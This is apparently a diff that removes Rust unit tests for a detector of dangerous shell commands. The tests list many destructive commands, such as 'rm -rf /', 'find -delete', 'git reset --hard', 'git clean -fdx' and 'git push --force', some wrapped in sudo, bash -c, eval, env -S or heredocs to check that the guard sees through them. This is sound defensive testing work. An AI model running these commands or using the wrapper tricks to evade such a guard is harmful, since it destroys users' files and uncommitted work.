-        let literal_find = bash(r#"bash -c "find /tmp/x -delete""#);
-        let dynamic_find = bash(r#"bash -c "find $DIR -delete""#);
-        assert_eq!(literal_find, Some(Match::ForcedRm));
-        assert_eq!(
-            dynamic_find, literal_find,
-            "nested bash -c find -delete with expansion must keep ForcedRm danger signal"
-        );
-
-        assert_eq!(bash(r#"sudo sh -c "rm $DIR""#), Some(Match::ForcedRm));
-        assert_eq!(bash(r#"bash -c "rm -rf \"/tmp/$DIR\"""#), Some(Match::ForcedRm));
-        assert_eq!(bash(r#"pwsh -Command "Remove-Item $DIR -Force""#), Some(Match::WindowsForceDelete));
-        assert_eq!(bash(r#"sh -c "echo $DIR""#), None, "safe nested command with expansion must not false-positive");
-    }
-
-    #[test]
-    fn arithmetic_expansion_classified_consistently_in_direct_and_nested_scripts() {
-        // Direct commands: arithmetic_expansion is recognized as dynamic (omitted from literal_commands
-        // and treated as an expanded operand by rm_forced even without -f).
-        assert_eq!(bash("rm $((1+1))"), Some(Match::ForcedRm));
-        assert_eq!(bash("rm -rf $((1+1))"), Some(Match::ForcedRm));
-        assert_eq!(bash(r#"rm "/tmp/$((1+1))""#), Some(Match::ForcedRm));
-        assert_eq!(literal_commands("rm -rf $((1+1))"), vec![vec!["rm".to_string(), "-rf".to_string()]]);
-
-        // Nested scripts: arithmetic_expansion inside a quoted or concatenated script operand is
-        // replaced with an opaque placeholder instead of discarding the entire operand.
-        for s in [
-            r#"sh -c "rm -rf $((1+1))""#,
-            r#"sh -c "rm -rf /tmp/$((1+1))""#,
-            r#"bash -c "find /tmp/$((i+1)) -delete""#,
-            r#"eval "rm -rf $((1+1))""#,
-            r#"sh -c 'rm -rf '/tmp/$((1+1))"#,
-        ] {
-            assert_eq!(bash(s), Some(Match::ForcedRm), "expected ForcedRm for {s}");
-        }
-        assert_eq!(
-            bash(r#"sh -c "echo $((1+1))""#),
-            None,
-            "safe nested command with arithmetic expansion must not false-positive"
-        );
-    }
-
-    #[test]
-    fn destructive_git_commands_are_detected_through_flags_and_wrappers() {
-        assert_eq!(Match::DestructiveGit.name(), "destructive_git");
-        for s in [
-            // git reset --hard
-            "git reset --hard",
-            "git reset --hard HEAD~1",
-            "git reset -q --hard origin/main",
-            "git reset --soft --hard HEAD",
-            "git -C repo reset --hard",
-            r#"git -C "$DIR" reset --hard"#,
-            "git -P -c color.ui=false --git-dir=/tmp/r --work-tree=/tmp/w reset --hard",
-            "/usr/bin/git reset --hard",
-            // git clean with -f / --force (non-dry-run)
-            "git clean -f",
-            "git clean -fd",
-            "git clean -fdx",
-            "git clean -df",
-            "git clean --force",
-            "git clean -n --no-dry-run -f",
-            "git -C sub clean -fd",
-            // git checkout discarding worktree changes
-            "git checkout -- file.txt",
-            "git checkout -- file.txt -h",
-            "git checkout -- .",
-            "git checkout HEAD -- file.txt",
-            r#"git checkout -- "$FILE""#,
-            "git checkout .",
-            "git checkout HEAD file.txt",
-            "git checkout -f",
-            "git checkout -f main",
-            "git checkout -qf main",
-            "git checkout --force HEAD",
-            "git checkout --ours file.txt",
-            "git checkout --pathspec-from-file=paths.txt",
-            // git restore modifying worktree
-            "git restore file.txt",
-            "git restore .",
-            "git restore -- file.txt",
-            r#"git restore "$FILE""#,
-            "git restore -s HEAD~1 file.txt",
-            "git restore -sSW file.txt",
-            "git restore --source=HEAD~1 file.txt",
-            "git restore --worktree file.txt",
-            "git restore -W file.txt",
-            "git restore -SW file.txt",
-            "git restore --staged --worktree file.txt",
-            "git restore --staged --no-staged file.txt",
-            "git restore --pathspec-from-file=paths.txt",
-            // git push --force / --force-with-lease / -f / +refspec
-            "git push --force",
-            "git push --force origin main",
-            "git push -f",
-            "git push -fu origin main",
-            "git push -uf origin main",
-            "git push --force-with-lease",
-            "git push --force-with-lease origin main",
-            "git push --force-with-lease=main:deadbeef origin main",
-            "git push --force-with-lease --force-if-includes origin main",
-            "git push origin +main",
-            "git push origin +HEAD:main",
-            "git push --repo=origin +main",
-            "git push origin -- +main",
-            // wrappers, control flow, escapes, heredoc, unparsable fallback
-            "sudo git reset --hard",
-            "env GIT_TRACE=1 git clean -fd",
-            "bash -c 'git push --force origin main'",
-            "eval 'git checkout -- file.txt'",
-            "trap 'git restore .' EXIT",
-            "find . -exec git checkout -- {} \\;",
-            "bash <<'EOF'\ngit reset --hard\nEOF",
-            r"g\it reset --hard",
-            "git reset --hard; )",
-        ] {
-            assert_eq!(bash(s), Some(Match::DestructiveGit), "expected DestructiveGit for: {s}");
-        }
-
-        // Direct argv API and PowerShell support.
-        assert_eq!(
-            dangerous_argv(&["git", "push", "--force-with-lease", "origin", "main"].map(str::to_string), false),
-            Some(Match::DestructiveGit)
-        );
-        assert_eq!(dangerous("git.exe reset --hard", true, true), Some(Match::DestructiveGit));
-        assert_eq!(dangerous("pwsh -Command \"git clean -fd\"", false, false), Some(Match::DestructiveGit));
-    }
-
-    #[test]
-    fn non_destructive_git_commands_do_not_false_positive() {
-        for s in [
-            "git status",
-            "git diff",
-            "git log -n 5",
-            "git --version",
-            "git --help reset --hard",
-            // reset look-alikes
-            "git reset",
-            "git reset HEAD",
-            "git reset --soft HEAD~1",
-            "git reset --mixed HEAD~1",
-            "git reset --hard --soft HEAD~1",
-            "git reset HEAD file.txt",
-            "git reset -- --hard",
-            "git reset --pathspec-from-file --hard",
-            "git reset --hard --help",
-            // clean look-alikes
-            "git clean -n",
-            "git clean -dn",
-            "git clean -fdn",
-            "git clean -n -f",
-            "git clean --dry-run --force",
-            "git clean -f --no-force",
-            "git clean -d",
-            "git clean -i",
-            "git clean -ef",
-            "git clean -e -f -n",
-            "git clean -- -f",
-            "git clean -fd --help",
-            // checkout look-alikes (branch switches & creation)
-            "git checkout",
-            "git checkout main",
-            "git checkout origin/main",
-            "git checkout -",
-            "git checkout -b feat",
-            "git checkout -b feat origin/main",
-            "git checkout -bfix origin/main",
-            "git checkout -B feat main",
-            "git checkout --orphan gh-pages",
-            "git checkout --detach v1.0",
-            "git checkout -d HEAD~1",
-            "git checkout -t origin/feat",
-            "git checkout -f --no-force main",
-            "git checkout --",
-            "git checkout -h -- file.txt",
-            // restore look-alikes (staged-only / no paths / help)
-            "git restore",
-            "git restore --staged file.txt",
-            "git restore -S file.txt",
-            "git restore --staged --source=HEAD~1 file.txt",
-            r#"git restore --staged "$FILE""#,
-            "git restore --no-worktree file.txt",
-            "git restore -s HEAD",
-            "git restore file.txt --help",
-            // push look-alikes
-            "git push",
-            "git push origin main",
-            "git push -u origin feat",
-            "git push --tags",
-            "git push --dry-run --force origin main",
-            "git push -nf origin main",
-            "git push --force --no-force origin main",
-            "git push --force-with-lease --no-force-with-lease origin main",
-            "git push -o force=true origin main",
-            "git push -ofoo origin main",
-            "git push -- --force",
-            "git push origin +",
-            "git push --force --help",
-            // string literals / comments, not executed
-            "echo 'git reset --hard'",
-            "printf '%s' 'git push --force'",
-        ] {
-            assert_eq!(bash(s), None, "unexpected match for non-destructive git command: {s}");
-        }
-        assert_eq!(dangerous("git status; git push origin main", true, true), None);
-    }
-
-    #[test]
-    fn always_ask_rules_take_precedence_over_destructive_git() {
-        assert_eq!(bash("git reset --hard && rm -rf /tmp/x"), Some(Match::ForcedRm));
-        assert_eq!(bash("git push --force; rm -rf /tmp/x; )"), Some(Match::ForcedRm));
-        assert_eq!(bash("find . -exec git checkout -- {} \\; -exec rm -rf {} \\;"), Some(Match::ForcedRm));
-        assert_eq!(
-            dangerous("git reset --hard; Remove-Item build -Force", true, true),
-            Some(Match::WindowsForceDelete)
-        );
-    }
-
-    #[test]
-    fn git_long_option_abbreviations_match_git_semantics() {
-        for s in [
-            // Dangerous abbreviated options
-            "git reset --h",
-            "git reset --ha",
-            "git clean --f",
-            "git clean --for",
-            "git clean -n --no-dry-r -f",
-            "git checkout --for main",
-            "git restore --w file.txt",
-            "git restore -S --wo file.txt",
-            "git restore --st --no-st file.txt",
-            "git push --force-w origin main",
-            "git push --force-with=main:deadbeef origin main",
-            "git push -n --no-dry-r --force origin main",
-        ] {
-            assert_eq!(bash(s), Some(Match::DestructiveGit), "expected DestructiveGit for abbreviated flag: {s}");
-        }
-        for s in [
-            // Non-destructive abbreviated options & ambiguous prefixes
-            "git reset --so HEAD~1",
-            "git clean --dry-r -f",
-            "git clean --f --no-f",
-            "git clean --force --no-for",
-            "git clean --ex -f -n",
-            "git restore --st file.txt",
-            "git restore --no-w file.txt",
-            "git push --dry-r --force origin main",
-            "git push --force-with-lease --no-force-w origin main",
-            "git push --f origin main", // ambiguous across force/force-with-lease/force-if-includes/follow-tags
-        ] {
-            assert_eq!(bash(s), None, "unexpected match for safe/ambiguous abbreviated flag: {s}");
-        }
-    }
-
-    /// Create an isolated temporary Git repository (clearing all inherited `GIT_*` env vars)
-    /// containing committed + modified tracked files, a `feature` branch, an annotated `v1.0` tag,
-    /// and a sibling non-repo directory `outside`.
-    fn init_test_git_repo() -> (tempfile::TempDir, PathBuf, PathBuf) {
-        let tmp = tempfile::tempdir().unwrap();
-        let repo = tmp.path().join("repo");
-        let sub = repo.join("sub");
-        let outside = tmp.path().join("outside");
-        std::fs::create_dir_all(&sub).unwrap();
-        std::fs::create_dir_all(&outside).unwrap();
-
-        let git = |args: &[&str]| {
-            let mut cmd = Command::new("git");
-            for (key, _) in std::env::vars_os() {
-                if key.to_string_lossy().starts_with("GIT_") {
-                    cmd.env_remove(key);
-                }
-            }
-            let status = cmd
-                .current_dir(&repo)
-                .args(args)
-                .stdin(Stdio::null())
-                .stdout(Stdio::null())
-                .stderr(Stdio::null())
-                .status()
-                .expect("git must be installed");
-            assert!(status.success(), "git {args:?} failed");
-        };
-
-        git(&["init", "-q", "-b", "main"]);
-        std::fs::write(repo.join("tracked.txt"), "v1\n").unwrap();
-        std::fs::write(sub.join("nested.txt"), "v1\n").unwrap();
-        std::fs::write(repo.join("main"), "file sharing branch name\n").unwrap();
-        std::fs::write(outside.join("tracked.txt"), "not a git repo\n").unwrap();
-        git(&["add", "tracked.txt", "sub/nested.txt", "main"]);
-        git(&[
-            "-c",
-            "user.name=Test",
-            "-c",
-            "user.email=t@example.com",
-            "-c",
-            "commit.gpgsign=false",
-            "commit",
-            "-q",
-            "-m",
-            "init",
-        ]);
-        git(&["branch", "feature"]);
-        git(&[
-            "-c",
-            "user.name=Test",
-            "-c",
-            "user.email=t@example.com",
-            "-c",
-            "tag.gpgsign=false",
-            "tag",
-            "-a",
-            "v1.0",
-            "-m",
-            "release",
-        ]);
-        // Modify tracked files to simulate uncommitted work that checkout would discard.
-        std::fs::write(repo.join("tracked.txt"), "uncommitted\n").unwrap();
-        std::fs::write(sub.join("nested.txt"), "uncommitted\n").unwrap();
-
-        (tmp, repo, outside)
-    }
-
-    #[test]
-    fn single_operand_git_checkout_distinguishes_files_from_branches_in_repo() {
-        let (_tmp, repo, outside) = init_test_git_repo();
-
-        let in_repo =
-            |cmd: &str| dangerous_with_options(cmd, false, Options { cwd: Some(&repo), ..Options::default() });
-
-        // Single-operand worktree file restores must match DestructiveGit.
-        for s in [
-            "git checkout tracked.txt",
-            "git checkout -q tracked.txt",
-            "git checkout sub/nested.txt",
-            "git -C sub checkout nested.txt",
-            "git -Csub checkout nested.txt",
-            "git checkout '*.txt'",
-            "git checkout ':(top)tracked.txt'",
-            "git checkout ':/tracked.txt'",
-        ] {
-            assert_eq!(in_repo(s), Some(Match::DestructiveGit), "expected DestructiveGit in repo for: {s}");
-        }
-
-        // Branch switches, tags, commits, merge-base syntax, ambiguous ref+file, and branch-mode flags must NOT match.
-        for s in [
-            "git checkout feature",
-            "git checkout v1.0",
-            "git checkout HEAD",
-            "git checkout -",
-            "git checkout main...feature",
-            "git checkout main", // resolves as branch ref too (git rejects ambiguous checkout)
-            "git checkout --detach tracked.txt",
-            "git checkout -t tracked.txt",
-            "git checkout --track tracked.txt",
-            "git checkout nonexistent-branch",
-        ] {
-            assert_eq!(in_repo(s), None, "unexpected match in repo for branch/non-path checkout: {s}");
-        }
-
-        // Outside a git repository, single-operand checkout is not flagged.
-        assert_eq!(
-            dangerous_with_options(
-                "git checkout tracked.txt",
-                false,
-                Options { cwd: Some(&outside), ..Options::default() }
-            ),
-            None
-        );
-    }
-
-    #[test]
-    fn disabled_rule_never_masks_other_enabled_rules_in_compound_command() {
-        let mut no_rm = MatchSet::EMPTY;
-        no_rm.insert(Match::ForcedRm);
-        let mut no_git = MatchSet::EMPTY;
-        no_git.insert(Match::DestructiveGit);
-        let mut no_win = MatchSet::EMPTY;
-        no_win.insert(Match::WindowsForceDelete);
-
-        assert_eq!(
-            dangerous_with_options(
-                "rm -rf dist && git clean -fdx",
-                false,
-                Options { disabled: no_rm, ..Options::default() }
-            ),
-            Some(Match::DestructiveGit)
-        );
-        assert_eq!(
-            dangerous_with_options(
-                "find . -delete -exec git clean -fd \\;",
-                false,
-                Options { disabled: no_rm, ..Options::default() }
-            ),
-            Some(Match::DestructiveGit)
-        );
-        assert_eq!(
-            dangerous_with_options(
-                "git reset --hard && rm -rf dist",
-                false,
-                Options { disabled: no_git, ..Options::default() }
-            ),
-            Some(Match::ForcedRm)
-        );
-        assert_eq!(
-            dangerous_with_options(
-                "Remove-Item build -Force; git reset --hard",
-                true,
-                Options { windows: true, disabled: no_win, ..Options::default() }
-            ),
-            Some(Match::DestructiveGit)
-        );
-    }
-
-    #[test]
-    fn disabled_destructive_git_skips_external_git_queries() {
-        let (_tmp, repo, _outside) = init_test_git_repo();
-
-        let mut no_git = MatchSet::EMPTY;
-        no_git.insert(Match::DestructiveGit);
-        let disabled_opts = Options { windows: true, cwd: Some(&repo), disabled: no_git };
-
-        GIT_REV_PARSE_QUERIES.with(|c| c.set(0));
-        assert_eq!(dangerous_with_options("git checkout tracked.txt", false, disabled_opts), None);
-        assert_eq!(
-            dangerous_argv_with_options(&["git", "checkout", "tracked.txt"].map(str::to_string), disabled_opts),
-            None
-        );
-        assert_eq!(dangerous_with_options("git checkout tracked.txt", true, disabled_opts), None);
-        assert_eq!(
-            dangerous_with_options("git checkout tracked.txt && rm -rf dist", false, disabled_opts),
-            Some(Match::ForcedRm)
-        );
-        assert_eq!(
-            GIT_REV_PARSE_QUERIES.with(std::cell::Cell::get),
-            0,
-            "disabled destructive_git must not spawn external git rev-parse queries"
-        );
-
-        // Sanity check: when enabled, the same command runs the query and detects DestructiveGit.
-        assert_eq!(
-            dangerous_with_options(
-                "git checkout tracked.txt",
-                false,
-                Options { cwd: Some(&repo), ..Options::default() }
-            ),
-            Some(Match::DestructiveGit)
-        );
-        assert_eq!(GIT_REV_PARSE_QUERIES.with(std::cell::Cell::get), 1);
-    }
-
-    #[test]
-    fn env_split_string_handles_bundled_short_flags_and_stops_at_operands() {
-        for cmd in [
-            "env -iS 'rm -rf /'",
-            "env -vS'rm -rf /'",
-            "nohup env -iS 'rm -rf /'",
-            "env --s 'rm -rf /'",
-            "env --split 'rm -rf /'",
-            "env --sp='rm -rf /'",
-            "nohup env --s 'rm -rf /'",
-        ] {
-            assert_eq!(dangerous(cmd, false, false), Some(Match::ForcedRm), "{cmd}");
-        }
-        assert_eq!(env_split_string_payload(&["-uS".into(), "ls".into()]), None);
-        assert_eq!(env_split_string_payload(&["FOO=1".into(), "ls".into(), "-S".into()]), None);
-        assert_eq!(dangerous("env -uS ls", false, false), None);
-        assert_eq!(dangerous("env FOO=1 ls -S", false, false), None);
-        assert_eq!(dangerous("env --u FOO ls", false, false), None);
-        assert_eq!(dangerous("env --u=FOO ls -S", false, false), None);
-    }
 }
